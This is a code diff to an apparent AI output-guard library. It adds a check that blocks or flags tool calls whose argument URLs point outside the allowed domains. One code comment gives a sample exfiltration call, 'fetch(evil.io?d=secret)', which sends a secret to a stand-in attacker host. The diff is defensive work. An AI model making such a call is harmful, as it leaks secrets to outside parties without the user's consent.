@@ -29,7 +29,9 @@ from llm_shield.detectors.output_guard import (
 )
 from llm_shield.detectors.pii import PIIMasker
 from llm_shield.detectors.tool_guard import (
+    TOOL_URL_REASON,
     argument_text,
+    foreign_argument_url,
     map_argument_strings,
     parse_arguments,
     tool_argument_pii,
@@ -226,6 +228,11 @@ class ResponseGuard:
         if self._inspect_text(decoded, rendered=False)[1]:
             return None, True
         output = self._engine.policy.output
+        if foreign_argument_url(parsed, output):
+            # A URL the tool would contact outside allowed_domains (fetch(evil.io?d=secret)).
+            if output.tool_argument_urls == "block" and self._violation([TOOL_URL_REASON]):
+                return None, True
+            self._note([TOOL_URL_REASON])
         masked, reasons, blocked = tool_argument_pii(parsed, self._masker, output)
         if blocked and self._violation(reasons):
             return None, True
